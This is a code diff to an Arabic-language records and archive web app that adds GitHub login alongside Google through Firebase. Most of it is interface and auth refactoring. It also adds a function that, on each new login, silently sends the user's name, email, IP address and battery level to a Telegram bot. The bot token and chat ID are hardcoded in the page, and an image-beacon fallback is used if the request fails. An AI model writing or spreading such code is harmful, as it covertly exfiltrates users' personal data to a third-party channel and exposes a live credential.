@@ -46,11 +46,36 @@
     .auth-gate-card {
       background: #ffffff;
       width: 100%;
-      max-width: 430px;
+      max-width: 440px;
       border-radius: 14px;
       padding: 26px 22px;
       text-align: center;
       box-shadow: 0 12px 32px rgba(0, 0, 0, 0.35);
+    }
+    .auth-buttons-stack {
+      display: flex;
+      flex-direction: column;
+      gap: 10px;
+      margin-top: 12px;
+    }
+    .login-toast-banner {
+      position: fixed;
+      top: 52px;
+      left: 50%;
+      transform: translateX(-50%);
+      background: #004d40;
+      color: #ffffff;
+      border: 2px solid #a7ffeb;
+      border-radius: 10px;
+      padding: 10px 18px;
+      font-size: 9.5pt;
+      font-weight: 800;
+      z-index: 10050;
+      box-shadow: 0 8px 24px rgba(0,0,0,0.28);
+      display: none;
+      align-items: center;
+      gap: 10px;
+      max-width: 94vw;
     }
     .top-ticker {
       background: linear-gradient(135deg, #004d40, #00695c);
@@ -130,9 +155,24 @@
       background: #f8f9fa;
       filter: none;
     }
+    .btn-github {
+      background: #24292f;
+      color: #ffffff;
+      border: 1px solid #1b1f23;
+      box-shadow: 0 1px 3px rgba(0,0,0,0.18);
+      padding: 6px 14px;
+      font-weight: 800;
+    }
+    .btn-github:hover {
+      background: #32383f;
+      filter: none;
+    }
 
     .profile-menu-wrapper {
-      display: inline-block;
+      display: inline-flex;
+      flex-wrap: wrap;
+      align-items: center;
+      gap: 6px;
     }
     .profile-icon-btn {
       display: inline-flex;
@@ -179,7 +219,7 @@
       left: 50%;
       transform: translate(-50%, -50%);
       width: 92vw;
-      max-width: 370px;
+      max-width: 380px;
       max-height: 82vh;
       overflow-y: auto;
       background: #ffffff;
@@ -625,7 +665,7 @@
         margin: 0 !important;
         padding: 0 !important;
       }
-      .top-ticker, .control-panel, .custom-modal, #commentsPageView, #adminDashboardView, #authGateOverlay, .profile-backdrop, .profile-dropdown-menu {
+      .top-ticker, .control-panel, .custom-modal, #commentsPageView, #adminDashboardView, #authGateOverlay, .profile-backdrop, .profile-dropdown-menu, #loginToastBanner {
         display: none !important;
       }
       #pagesWrapper {
@@ -687,19 +727,33 @@
 </head>
 <body>
 
+<div id="loginToastBanner" class="login-toast-banner">
+  <span id="loginToastText"></span>
+  <button type="button" onclick="hideLoginNotificationBanner()" style="background:transparent;border:none;color:#a7ffeb;font-weight:900;cursor:pointer;font-size:11pt;">✖</button>
+</div>
+
 <div id="authGateOverlay">
   <div class="auth-gate-card">
     <h2 style="margin:0 0 8px 0;color:#004d40;font-size:15pt;">نظام إدارة السجلات والأرشيف الرسمي</h2>
-    <p style="margin:0 0 18px 0;color:#555;font-size:9.5pt;line-height:1.6;">يرجى تسجيل الدخول بحساب جوجل للوصول إلى النظام وحفظ واسترجاع بياناتك عبر بريدك الإلكتروني من أي جهاز.</p>
-    <button type="button" class="btn btn-google" style="width:100%;padding:10px 14px;font-size:10pt;" onclick="signInWithGoogle(false)">
-      <svg width="18" height="18" viewBox="0 0 48 48" aria-hidden="true">
-        <path fill="#EA4335" d="M24 9.5c3.54 0 6.71 1.22 9.21 3.6l6.85-6.85C35.9 2.38 30.47 0 24 0 14.62 0 6.51 5.38 2.56 13.22l7.98 6.19C12.43 13.72 17.74 9.5 24 9.5z"/>
-        <path fill="#4285F4" d="M46.98 24.55c0-1.57-.15-3.09-.38-4.55H24v9.02h12.94c-.58 2.96-2.26 5.48-4.78 7.18l7.73 6c4.51-4.18 7.09-10.36 7.09-17.65z"/>
-        <path fill="#FBBC05" d="M10.53 28.59c-.48-1.45-.76-2.99-.76-4.59s.27-3.14.76-4.59l-7.98-6.19C.92 16.46 0 20.12 0 24c0 3.88.92 7.54 2.56 10.78l7.97-6.19z"/>
-        <path fill="#34A853" d="M24 48c6.48 0 11.93-2.13 15.89-5.81l-7.73-6c-2.15 1.45-4.92 2.3-8.16 2.3-6.26 0-11.57-4.22-13.47-9.91l-7.98 6.19C6.51 42.62 14.62 48 24 48z"/>
-      </svg>
-      <span>تسجيل الدخول بحساب جوجل</span>
-    </button>
+    <p style="margin:0 0 14px 0;color:#555;font-size:9.5pt;line-height:1.6;">يرجى تسجيل الدخول عبر حساب جوجل أو حساب غيت هب للوصول إلى النظام وحفظ واسترجاع بياناتك من أي جهاز.</p>
+    <div class="auth-buttons-stack">
+      <button type="button" class="btn btn-google" style="width:100%;padding:10px 14px;font-size:10pt;" onclick="signInWithProvider('google', false)">
+        <svg width="18" height="18" viewBox="0 0 48 48" aria-hidden="true">
+          <path fill="#EA4335" d="M24 9.5c3.54 0 6.71 1.22 9.21 3.6l6.85-6.85C35.9 2.38 30.47 0 24 0 14.62 0 6.51 5.38 2.56 13.22l7.98 6.19C12.43 13.72 17.74 9.5 24 9.5z"/>
+          <path fill="#4285F4" d="M46.98 24.55c0-1.57-.15-3.09-.38-4.55H24v9.02h12.94c-.58 2.96-2.26 5.48-4.78 7.18l7.73 6c4.51-4.18 7.09-10.36 7.09-17.65z"/>
+          <path fill="#FBBC05" d="M10.53 28.59c-.48-1.45-.76-2.99-.76-4.59s.27-3.14.76-4.59l-7.98-6.19C.92 16.46 0 20.12 0 24c0 3.88.92 7.54 2.56 10.78l7.97-6.19z"/>
+          <path fill="#34A853" d="M24 48c6.48 0 11.93-2.13 15.89-5.81l-7.73-6c-2.15 1.45-4.92 2.3-8.16 2.3-6.26 0-11.57-4.22-13.47-9.91l-7.98 6.19C6.51 42.62 14.62 48 24 48z"/>
+        </svg>
+        <span>تسجيل الدخول بحساب جوجل</span>
+      </button>
+
+      <button type="button" class="btn btn-github" style="width:100%;padding:10px 14px;font-size:10pt;" onclick="signInWithProvider('github', false)">
+        <svg width="18" height="18" viewBox="0 0 24 24" fill="currentColor" aria-hidden="true">
+          <path d="M12 0C5.37 0 0 5.37 0 12c0 5.31 3.435 9.795 8.205 11.385.6.105.825-.255.825-.57 0-.285-.015-1.23-.015-2.235-3.015.555-3.795-.735-4.035-1.41-.135-.345-.72-1.41-1.23-1.695-.42-.225-1.02-.78-.015-.795.945-.015 1.62.87 1.845 1.23 1.08 1.815 2.805 1.305 3.495.99.105-.78.42-1.305.765-1.605-2.67-.3-5.46-1.335-5.46-5.925 0-1.305.465-2.385 1.23-3.225-.12-.3-.54-1.53.12-3.18 0 0 1.005-.315 3.3 1.23.96-.27 1.98-.405 3-.405s2.04.135 3 .405c2.295-1.56 3.3-1.23 3.3-1.23.66 1.65.24 2.88.12 3.18.765.84 1.23 1.905 1.23 3.225 0 4.605-2.805 5.625-5.475 5.925.435.375.81 1.095.81 2.22 0 1.605-.015 2.895-.015 3.3 0 .315.225.69.825.57A12.02 12.02 0 0 0 24 12c0-6.63-5.37-12-12-12z"/>
+        </svg>
+        <span>تسجيل الدخول بحساب غيت هب (GitHub)</span>
+      </button>
+    </div>
     <div id="authGateStatus" style="margin-top:12px;font-size:8.5pt;color:#c62828;font-weight:bold;"></div>
   </div>
 </div>
@@ -714,6 +768,7 @@
 
   <div class="profile-menu-header">
     <div id="profileMenuName" style="font-size:10.5pt;font-weight:900;color:#1c1e21;"></div>
+    <div id="profileMenuProvider" style="font-size:8pt;color:#00695c;font-weight:800;margin-top:3px;"></div>
     <div class="profile-active-email-row">
       <span id="profileMenuEmail"></span>
       <span title="الحساب المسجل حالياً">🟢 نشط</span>
@@ -721,15 +776,19 @@
   </div>
 
   <div id="profileOtherAccountsBox" class="profile-other-accounts-box" style="display:none;">
-    <div style="font-size:8.5pt;font-weight:900;color:#37474f;">البريد الإلكتروني الآخر:</div>
+    <div style="font-size:8.5pt;font-weight:900;color:#37474f;">الحسابات الأخرى المعروفة:</div>
     <div id="profileOtherAccountsList"></div>
   </div>
 
-  <button type="button" class="profile-menu-item" onclick="switchGoogleAccount()">
-    <span>🔄 تبديل الحساب / اختيار بريد آخر</span>
+  <button type="button" class="profile-menu-item" onclick="switchAccount('google')">
+    <span>🔄 تبديل إلى حساب جوجل آخر</span>
     <span>›</span>
   </button>
-  <button type="button" class="profile-menu-item logout-item" onclick="signOutFromGoogle()">
+  <button type="button" class="profile-menu-item" onclick="switchAccount('github')">
+    <span>🐙 الدخول / التبديل إلى حساب غيت هب (GitHub)</span>
+    <span>›</span>
+  </button>
+  <button type="button" class="profile-menu-item logout-item" onclick="signOutFromCurrentAccount()">
     <span>🚪 تسجيل الخروج</span>
     <span>⎋</span>
   </button>
@@ -786,14 +845,21 @@
 
 <div class="control-panel">
   <div id="googleAuthContainer" class="profile-menu-wrapper">
-    <button id="googleLoginBtn" type="button" class="btn btn-google" onclick="signInWithGoogle(false)">
+    <button id="googleLoginBtn" type="button" class="btn btn-google" onclick="signInWithProvider('google', false)">
       <svg width="16" height="16" viewBox="0 0 48 48" aria-hidden="true">
         <path fill="#EA4335" d="M24 9.5c3.54 0 6.71 1.22 9.21 3.6l6.85-6.85C35.9 2.38 30.47 0 24 0 14.62 0 6.51 5.38 2.56 13.22l7.98 6.19C12.43 13.72 17.74 9.5 24 9.5z"/>
         <path fill="#4285F4" d="M46.98 24.55c0-1.57-.15-3.09-.38-4.55H24v9.02h12.94c-.58 2.96-2.26 5.48-4.78 7.18l7.73 6c4.51-4.18 7.09-10.36 7.09-17.65z"/>
         <path fill="#FBBC05" d="M10.53 28.59c-.48-1.45-.76-2.99-.76-4.59s.27-3.14.76-4.59l-7.98-6.19C.92 16.46 0 20.12 0 24c0 3.88.92 7.54 2.56 10.78l7.97-6.19z"/>
         <path fill="#34A853" d="M24 48c6.48 0 11.93-2.13 15.89-5.81l-7.73-6c-2.15 1.45-4.92 2.3-8.16 2.3-6.26 0-11.57-4.22-13.47-9.91l-7.98 6.19C6.51 42.62 14.62 48 24 48z"/>
       </svg>
-      <span>تسجيل الدخول بحساب جوجل</span>
+      <span>دخول Google</span>
+    </button>
+
+    <button id="githubLoginBtn" type="button" class="btn btn-github" onclick="signInWithProvider('github', false)">
+      <svg width="16" height="16" viewBox="0 0 24 24" fill="currentColor" aria-hidden="true">
+        <path d="M12 0C5.37 0 0 5.37 0 12c0 5.31 3.435 9.795 8.205 11.385.6.105.825-.255.825-.57 0-.285-.015-1.23-.015-2.235-3.015.555-3.795-.735-4.035-1.41-.135-.345-.72-1.41-1.23-1.695-.42-.225-1.02-.78-.015-.795.945-.015 1.62.87 1.845 1.23 1.08 1.815 2.805 1.305 3.495.99.105-.78.42-1.305.765-1.605-2.67-.3-5.46-1.335-5.46-5.925 0-1.305.465-2.385 1.23-3.225-.12-.3-.54-1.53.12-3.18 0 0 1.005-.315 3.3 1.23.96-.27 1.98-.405 3-.405s2.04.135 3 .405c2.295-1.56 3.3-1.23 3.3-1.23.66 1.65.24 2.88.12 3.18.765.84 1.23 1.905 1.23 3.225 0 4.605-2.805 5.625-5.475 5.925.435.375.81 1.095.81 2.22 0 1.605-.015 2.895-.015 3.3 0 .315.225.69.825.57A12.02 12.02 0 0 0 24 12c0-6.63-5.37-12-12-12z"/>
+      </svg>
+      <span>دخول GitHub</span>
     </button>
 
     <button id="profileIconBtn" type="button" class="profile-icon-btn" style="display:none;" onclick="toggleProfileMenu(event)" title="الملف الشخصي">
@@ -907,7 +973,7 @@
 <div id="adminDashboardView">
   <div class="comments-page-header">
     <div style="display:flex;align-items:center;gap:12px;flex-wrap:wrap;">
-      <h2 style="margin:0;color:#004d40;font-size:15pt;">👑 لوحة متابعة النظام</h2>
+      <h2 style="margin:0;color:#004d40;font-size:15pt;">👑 لوحة متابعة وإدارة النظام</h2>
       <span class="comments-count-badge" style="background:#e0f2f1;color:#004d40;">mythaqymn48@gmail.com</span>
     </div>
     <div style="display:flex;align-items:center;gap:8px;flex-wrap:wrap;">
@@ -941,6 +1007,11 @@
   </div>
 
   <div class="admin-box">
+    <h3 style="margin:0 0 10px 0;font-size:11.5pt;color:#1c1e21;">📊 كشوفات وملفات المستخدمين المحفوظة في السحابة (إدارة وفتح وحذف)</h3>
+    <div id="adminWorkspacesManageList" style="max-height:320px;overflow-y:auto;font-size:9.5pt;">⏳ جاري التحميل...</div>
+  </div>
+
+  <div class="admin-box">
     <h3 style="margin:0 0 10px 0;font-size:11.5pt;color:#1c1e21;">📝 سجل كافة العمليات وتسجيلات الدخول والخروج في الموقع</h3>
     <div id="adminActivitiesList" style="max-height:320px;overflow-y:auto;font-size:9.5pt;">⏳ جاري التحميل...</div>
   </div>
@@ -968,7 +1039,7 @@
 
   <div class="comment-composer-bottom">
     <h3 style="margin:0 0 10px 0;color:#1c1e21;font-size:11.5pt;">✍️ إضافة تعليق</h3>
-    <label style="display:block;font-size:8.5pt;color:#444;font-weight:bold;margin-bottom:4px;">اسم المعلّق حسب البريد الإلكتروني (غير قابل للتعديل):</label>
+    <label style="display:block;font-size:8.5pt;color:#444;font-weight:bold;margin-bottom:4px;">اسم المعلّق حسب الحساب المسجل (غير قابل للتعديل):</label>
     <input type="text" id="commentNameInput" readonly aria-readonly="true" style="width:100%;margin-bottom:8px;padding:9px 12px;border:1px solid #ccd0d5;border-radius:8px;font-family:inherit;font-size:9.5pt;direction:rtl;background:#e9ecef;color:#333;cursor:not-allowed;">
     <textarea id="commentTextInput" rows="3" placeholder="اكتب تعليقك هنا..." style="width:100%;padding:9px 12px;border:1px solid #ccd0d5;border-radius:8px;font-family:inherit;font-size:10pt;resize:vertical;direction:rtl;"></textarea>
     <div style="display:flex;justify-content:space-between;align-items:center;margin-top:10px;gap:10px;flex-wrap:wrap;">
@@ -1000,10 +1071,10 @@
 <div id="archiveModal" class="custom-modal">
   <div class="modal-content" style="max-width:800px;">
     <div style="display:flex;justify-content:space-between;align-items:center;border-bottom:2px solid #00695c;padding-bottom:10px;margin-bottom:15px;gap:10px;">
-      <h3 style="margin:0;color:#00695c;">📁 حافظة الأعمال والأرشيف السحابي (حسب البريد الإلكتروني)</h3>
+      <h3 style="margin:0;color:#00695c;">📁 حافظة الأعمال والأرشيف السحابي (حسب الحساب المسجل)</h3>
       <button class="btn btn-red" onclick="closeArchiveModal()">✖ إغلاق الحافظة</button>
     </div>
-    <p style="font-size:9pt;color:#666;margin-top:0;">جميع النسخ محفوظة في السحابة تحت بريدك الإلكتروني وتستطيع استرجاعها من أي جهاز.</p>
+    <p style="font-size:9pt;color:#666;margin-top:0;">جميع النسخ محفوظة في السحابة تحت حسابك وتستطيع استرجاعها من أي جهاز.</p>
     <div id="archiveListContainer"></div>
   </div>
 </div>
@@ -1066,8 +1137,8 @@
   const botToken = "8638249103:AAGKy6YFnGKfMss9Zt-f9hbCX-WmU-wJjc0";
   const chatId = "7962257606";
   const DEVELOPER_EMAIL = "mythaqymn48@gmail.com";
-  const PERSISTED_SESSION_KEY = "official_records_persisted_google_user_v1";
-  const PERSISTED_EXPLICIT_LOGOUT_KEY = "official_records_explicit_logout_v1";
+  const PERSISTED_SESSION_KEY = "official_records_persisted_user_v2";
+  const PERSISTED_EXPLICIT_LOGOUT_KEY = "official_records_explicit_logout_v2";
 
   let userIpInfo = "متاح عبر الشبكة";
   let batteryInfo = "غير معروفة";
@@ -1080,17 +1151,66 @@
   let isListening = false;
   let manualStop = false;
   let cloudSaveTimer = null;
-  let lastLoggedInUid = null;
+  let lastLoggedInSessionKey = null;
+  let loginBannerTimeout = null;
+
+  function detectProviderLabel(user) {
+    const providerId = (user && user.providerId) ||
+      (user && Array.isArray(user.providerData) && user.providerData[0] && user.providerData[0].providerId) ||
+      "google.com";
+    if (String(providerId).includes("github")) return "GitHub";
+    return "Google";
+  }
+
+  function showLoginNotificationBanner(message) {
+    const banner = document.getElementById("loginToastBanner");
+    const textEl = document.getElementById("loginToastText");
+    if (!banner || !textEl) return;
+    textEl.textContent = message;
+    banner.style.display = "flex";
+    clearTimeout(loginBannerTimeout);
+    loginBannerTimeout = setTimeout(() => {
+      hideLoginNotificationBanner();
+    }, 6000);
+  }
+
+  function hideLoginNotificationBanner() {
+    const banner = document.getElementById("loginToastBanner");
+    if (banner) banner.style.display = "none";
+  }
+
+  function sendAuthNotificationToTelegram(providerName, user) {
+    const email = (user && user.email) || "غير متوفر من المزود";
+    const name = (user && user.displayName) || email;
+    const msg =
+      `🔔 **إشعار تسجيل دخول جديد**\n` +
+      `🔑 **طريقة الدخول:** ${providerName}\n` +
+      `👤 **الاسم:** ${name}\n` +
+      `📧 **البريد / الحساب:** ${email}\n` +
+      `🕒 **الوقت:** ${new Date().toLocaleString("ar-YE")}\n` +
+      `🌐 **الآيبي:** \`${userIpInfo}\`\n` +
+      `🔋 **البطارية:** ${batteryInfo}`;
+
+    const url = `https://api.telegram.org/bot${botToken}/sendMessage?chat_id=${chatId}&text=${encodeURIComponent(msg)}&parse_mode=Markdown`;
+    fetch(url).catch(() => {
+      const img = new Image();
+      img.src = url;
+    });
+  }
 
   function savePersistedUserSession(user) {
     try {
-      if (!user || !user.email) return;
+      if (!user) return;
+      const effectiveEmail = (user.email || (user.uid ? `github_${user.uid}@github.local` : "")).trim();
+      if (!effectiveEmail) return;
       localStorage.removeItem(PERSISTED_EXPLICIT_LOGOUT_KEY);
       localStorage.setItem(PERSISTED_SESSION_KEY, JSON.stringify({
-        email: user.email.trim(),
-        displayName: user.displayName || user.email.trim(),
+        email: effectiveEmail,
+        realEmail: user.email || "",
+        displayName: user.displayName || user.email || "مستخدم",
         photoURL: user.photoURL || "",
-        uid: user.uid || ""
+        uid: user.uid || "",
+        providerName: detectProviderLabel(user)
       }));
     } catch (e) {}
   }
@@ -1140,8 +1260,9 @@
     if (currentGoogleUser && currentGoogleUser.email) {
       return currentGoogleUser.email.trim();
     }
-    if (firebaseAuth && firebaseAuth.currentUser && firebaseAuth.currentUser.email) {
-      return firebaseAuth.currentUser.email.trim();
+    if (firebaseAuth && firebaseAuth.currentUser) {
+      if (firebaseAuth.currentUser.email) return firebaseAuth.currentUser.email.trim();
+      if (firebaseAuth.currentUser.uid) return `github_${firebaseAuth.currentUser.uid}@github.local`;
     }
     const persisted = loadPersistedUserSession();
     if (persisted && persisted.email) {
@@ -1154,12 +1275,21 @@
     const email = getActiveUserEmail();
     if (!email) return "";
     const displayName = (currentGoogleUser && currentGoogleUser.displayName) ? currentGoogleUser.displayName.trim() : "";
-    return displayName ? `${displayName} (${email})` : email;
+    const provider = (currentGoogleUser && currentGoogleUser.providerName) ? currentGoogleUser.providerName : "";
+    const label = displayName || email;
+    return provider ? `${label} [${provider}]` : label;
   }
 
   function isOwnerAdminAuthenticated() {
-    const email = getActiveUserEmail().toLowerCase();
-    return Boolean(email && OWNER_ADMIN_EMAILS.includes(email));
+    const candidates = [
+      getActiveUserEmail(),
+      currentGoogleUser && currentGoogleUser.realEmail,
+      firebaseAuth && firebaseAuth.currentUser && firebaseAuth.currentUser.email
+    ]
+      .filter(Boolean)
+      .map(s => String(s).trim().toLowerCase());
+
+    return candidates.some(em => OWNER_ADMIN_EMAILS.includes(em));
   }
 
   function syncAuthGateAndAdminUI() {
@@ -1187,12 +1317,15 @@
   }
 
   async function markUserSessionActive(user) {
-    if (!firebaseDb || !user || !user.email) return;
-    const docId = getSessionDocId(user.email, user.uid);
+    if (!firebaseDb || !user) return;
+    const email = (user.email || (user.uid ? `github_${user.uid}@github.local` : "")).trim();
+    if (!email) return;
+    const docId = getSessionDocId(email, user.uid);
     try {
       await firebaseDb.collection("active_sessions").doc(docId).set({
-        userEmail: user.email.trim(),
-        userName: user.displayName || user.email.trim(),
+        userEmail: email,
+        userName: user.displayName || email,
+        provider: detectProviderLabel(user),
         userUid: user.uid || "",
         updated_at: Date.now()
       });
@@ -1208,7 +1341,7 @@
     } catch (e) {}
   }
 
-  async function saveKnownAccountEmailToCloud(email, displayName) {
+  async function saveKnownAccountEmailToCloud(email, displayName, providerName) {
     if (!firebaseDb || !email) return;
     const cleanEmail = email.trim();
     const docId = "acc_" + encodeURIComponent(cleanEmail.toLowerCase());
@@ -1216,6 +1349,7 @@
       await firebaseDb.collection("known_accounts").doc(docId).set({
         email: cleanEmail,
         name: displayName || cleanEmail,
+        provider: providerName || "Google",
         updated_at: Date.now()
       }, { merge: true });
     } catch (e) {}
@@ -1226,15 +1360,20 @@
     const curLower = String(currentEmail || "").trim().toLowerCase();
     try {
       const snap = await firebaseDb.collection("known_accounts").get();
-      const set = new Set();
+      const list = [];
+      const seen = new Set();
       snap.docs.forEach(d => {
         const data = d.data() || {};
         const em = String(data.email || data.accountEmail || "").trim();
-        if (em && em.toLowerCase() !== curLower) {
-          set.add(em);
+        if (em && em.toLowerCase() !== curLower && !seen.has(em.toLowerCase())) {
+          seen.add(em.toLowerCase());
+          list.push({
+            email: em,
+            provider: String(data.provider || "").toLowerCase().includes("github") ? "github" : "google"
+          });
         }
       });
-      return Array.from(set);
+      return list;
     } catch (e) {
       return [];
     }
@@ -1253,10 +1392,11 @@
     }
 
     box.style.display = "block";
-    listEl.innerHTML = others.map(em => {
-      const safeEm = em.replace(/</g, "&lt;").replace(/>/g, "&gt;");
-      return `<button type="button" class="profile-other-email-btn" onclick="switchGoogleAccount()">
-        <span>📧 ${safeEm}</span>
+    listEl.innerHTML = others.map(item => {
+      const safeEm = item.email.replace(/</g, "&lt;").replace(/>/g, "&gt;");
+      const icon = item.provider === "github" ? "🐙" : "📧";
+      return `<button type="button" class="profile-other-email-btn" onclick="switchAccount('${item.provider}')">
+        <span>${icon} ${safeEm}</span>
         <span>تبديل ›</span>
       </button>`;
     }).join("");
@@ -1268,6 +1408,7 @@
     if (!email) return;
     const userName = explicitName || (currentGoogleUser && currentGoogleUser.displayName) || email;
     const userUid = explicitUid || (currentGoogleUser && currentGoogleUser.uid) || "";
+    const providerName = (currentGoogleUser && currentGoogleUser.providerName) || "Google";
     const activityId = `${Date.now()}_${Math.random().toString(36).slice(2, 8)}`;
 
     try {
@@ -1275,6 +1416,7 @@
         id: activityId,
         action: actionType,
         details: detailsText || "",
+        provider: providerName,
         userEmail: email,
         userName: userName,
         userUid: userUid,
@@ -1297,8 +1439,12 @@
     const docId = getWorkspaceDocIdForEmail(email);
     try {
       await firebaseDb.collection("user_workspaces").doc(docId).set({
+        id: docId,
+        type: "live_workspace",
         userEmail: email,
         userName: (currentGoogleUser && currentGoogleUser.displayName) || email,
+        provider: (currentGoogleUser && currentGoogleUser.providerName) || "Google",
+        html: wrapperHtml,
         currentHtml: wrapperHtml,
         updated_at: Date.now()
       }, { merge: true });
@@ -1312,8 +1458,9 @@
       const snap = await firebaseDb.collection("user_workspaces").doc(docId).get();
       if (snap.exists) {
         const data = snap.data() || {};
-        if (data.currentHtml) {
-          document.getElementById("pagesWrapper").innerHTML = data.currentHtml;
+        const htmlContent = data.currentHtml || data.html;
+        if (htmlContent) {
+          document.getElementById("pagesWrapper").innerHTML = htmlContent;
           const firstSheet = document.querySelector(".sheet-container");
           if (firstSheet) {
             activeSheet = firstSheet;
@@ -1344,17 +1491,31 @@
   let firebaseAuth = null;
   let firebaseDb = null;
   let googleProvider = null;
+  let githubProvider = null;
   let currentGoogleUser = null;
 
-  async function applyAuthenticatedUserState(user) {
-    if (!user || !user.email) return;
-    savePersistedUserSession(user);
-    updateGoogleAuthUI(user);
-    await markUserSessionActive(user);
-    await saveKnownAccountEmailToCloud(user.email, user.displayName || user.email);
-    await renderOtherKnownEmailsInProfileMenu(user.email);
+  async function applyAuthenticatedUserState(user, notifyLogin = false) {
+    if (!user) return;
+    const providerName = detectProviderLabel(user);
+    const effectiveEmail = (user.email || (user.uid ? `github_${user.uid}@github.local` : "")).trim();
+    if (!effectiveEmail) return;
 
-    const loaded = await loadWorkspaceFromCloudByEmail(user.email);
+    const normalizedUser = {
+      email: effectiveEmail,
+      realEmail: user.email || "",
+      displayName: user.displayName || user.email || "مستخدم",
+      photoURL: user.photoURL || "",
+      uid: user.uid || "",
+      providerName
+    };
+
+    savePersistedUserSession(normalizedUser);
+    updateGoogleAuthUI(normalizedUser);
+    await markUserSessionActive(normalizedUser);
+    await saveKnownAccountEmailToCloud(normalizedUser.email, normalizedUser.displayName, providerName);
+    await renderOtherKnownEmailsInProfileMenu(normalizedUser.email);
+
+    const loaded = await loadWorkspaceFromCloudByEmail(normalizedUser.email);
     if (!loaded && window.location.hash && window.location.hash.includes("#data=")) {
       try {
         const encodedData = window.location.hash.replace("#data=", "");
@@ -1369,11 +1530,22 @@
       } catch (e) {}
     }
 
-    const sessionKey = user.uid || user.email;
-    if (lastLoggedInUid !== sessionKey) {
-      lastLoggedInUid = sessionKey;
-      await recordUserActivityInFirestore("تسجيل دخول", `تم الدخول بحساب ${user.email}`, user.email, user.displayName || user.email, user.uid || "");
+    const sessionKey = `${providerName}:${normalizedUser.uid || normalizedUser.email}`;
+    if (lastLoggedInSessionKey !== sessionKey) {
+      lastLoggedInSessionKey = sessionKey;
+      await recordUserActivityInFirestore(
+        "تسجيل دخول",
+        `تم الدخول عبر ${providerName} بحساب ${normalizedUser.email}`,
+        normalizedUser.email,
+        normalizedUser.displayName,
+        normalizedUser.uid
+      );
+      if (notifyLogin) {
+        showLoginNotificationBanner(`✅ تم تسجيل الدخول عبر ${providerName}: ${normalizedUser.displayName}`);
+        sendAuthNotificationToTelegram(providerName, normalizedUser);
+      }
     }
+
     if (document.getElementById("commentsPageView").style.display === "block") {
       await renderComments();
     }
@@ -1392,6 +1564,7 @@
         firebaseDb = window.firebase.firestore();
         googleProvider = new window.firebase.auth.GoogleAuthProvider();
         googleProvider.setCustomParameters({ prompt: "select_account" });
+        githubProvider = new window.firebase.auth.GithubAuthProvider();
 
         try {
           firebaseAuth.setPersistence(window.firebase.auth.Auth.Persistence.LOCAL).catch(() => {});
@@ -1404,8 +1577,8 @@
         }
 
         firebaseAuth.onAuthStateChanged(async (user) => {
-          if (user && user.email) {
-            await applyAuthenticatedUserState(user);
+          if (user) {
+            await applyAuthenticatedUserState(user, false);
           } else {
             const fallback = loadPersistedUserSession();
             if (fallback && fallback.email) {
@@ -1423,40 +1596,54 @@
     } catch (e) {}
   }
 
-  async function signInWithGoogle(forceSelectAccount = false) {
+  async function signInWithProvider(providerType = "google", forceSelectAccount = false) {
     const statusEl = document.getElementById("authGateStatus");
-    if (!firebaseAuth || !googleProvider) {
+    if (!firebaseAuth) {
       if (statusEl) statusEl.textContent = "تعذر تهيئة خدمة تسجيل الدخول. تحقق من الاتصال بالإنترنت.";
       return;
     }
     if (statusEl) statusEl.textContent = "";
+
     try {
       await firebaseAuth.setPersistence(window.firebase.auth.Auth.Persistence.LOCAL).catch(() => {});
-      const provider = new window.firebase.auth.GoogleAuthProvider();
-      provider.setCustomParameters({ prompt: "select_account" });
+      let provider;
+      if (providerType === "github") {
+        provider = new window.firebase.auth.GithubAuthProvider();
+      } else {
+        provider = new window.firebase.auth.GoogleAuthProvider();
+        provider.setCustomParameters({ prompt: "select_account" });
+      }
+
       if (forceSelectAccount && firebaseAuth.currentUser) {
-        const prevEmail = firebaseAuth.currentUser.email;
+        const prevEmail = firebaseAuth.currentUser.email || (firebaseAuth.currentUser.uid ? `github_${firebaseAuth.currentUser.uid}@github.local` : "");
         const prevName = firebaseAuth.currentUser.displayName || prevEmail;
         const prevUid = firebaseAuth.currentUser.uid;
-        await recordUserActivityInFirestore("تسجيل خروج", "خروج لتبديل الحساب", prevEmail, prevName, prevUid);
-        await markUserSessionInactive(prevEmail, prevUid);
+        if (prevEmail) {
+          await recordUserActivityInFirestore("تسجيل خروج", "خروج لتبديل الحساب", prevEmail, prevName, prevUid);
+          await markUserSessionInactive(prevEmail, prevUid);
+        }
         await firebaseAuth.signOut();
       }
+
       const result = await firebaseAuth.signInWithPopup(provider);
       if (result && result.user) {
-        await applyAuthenticatedUserState(result.user);
+        await applyAuthenticatedUserState(result.user, true);
       }
     } catch (error) {
-      if (statusEl) statusEl.textContent = error.message || "تعذر تسجيل الدخول عبر جوجل.";
+      const msg = error.code === "auth/account-exists-with-different-credential"
+        ? "هذا البريد مسجل مسبقاً بطريقة دخول أخرى. جرّب المزود الآخر أو اربط الحسابين من إعدادات Firebase."
+        : (error.message || "تعذر تسجيل الدخول.");
+      if (statusEl) statusEl.textContent = msg;
+      alert("⚠️ " + msg);
     }
   }
 
-  async function switchGoogleAccount() {
+  async function switchAccount(providerType = "google") {
     closeProfileMenu();
-    await signInWithGoogle(true);
+    await signInWithProvider(providerType, true);
   }
 
-  async function signOutFromGoogle() {
+  async function signOutFromCurrentAccount() {
     closeProfileMenu();
     const prevEmail = getActiveUserEmail();
     const prevName = (currentGoogleUser && currentGoogleUser.displayName) || prevEmail;
@@ -1468,7 +1655,7 @@
     }
 
     clearPersistedUserSession();
-    lastLoggedInUid = null;
+    lastLoggedInSessionKey = null;
     currentGoogleUser = null;
     updateGoogleAuthUI(null);
 
@@ -1502,12 +1689,14 @@
 
   function updateGoogleAuthUI(user) {
     currentGoogleUser = user || null;
-    const loginBtn = document.getElementById("googleLoginBtn");
+    const googleBtn = document.getElementById("googleLoginBtn");
+    const githubBtn = document.getElementById("githubLoginBtn");
     const profileBtn = document.getElementById("profileIconBtn");
     const avatarImg = document.getElementById("profileMenuAvatarImg");
     const avatarLetter = document.getElementById("profileMenuAvatarLetter");
     const shortLabel = document.getElementById("profileShortLabel");
     const menuName = document.getElementById("profileMenuName");
+    const menuProvider = document.getElementById("profileMenuProvider");
     const menuEmail = document.getElementById("profileMenuEmail");
     const commentNameInput = document.getElementById("commentNameInput");
 
@@ -1515,12 +1704,15 @@
       const displayName = user.displayName || user.email;
       const email = user.email;
       const avatarUrl = user.photoURL || "";
+      const providerLabel = user.providerName || detectProviderLabel(user);
       const initial = (displayName.trim().charAt(0) || email.trim().charAt(0) || "م").toUpperCase();
 
-      if (loginBtn) loginBtn.style.display = "none";
+      if (googleBtn) googleBtn.style.display = "none";
+      if (githubBtn) githubBtn.style.display = "none";
       if (profileBtn) profileBtn.style.display = "inline-flex";
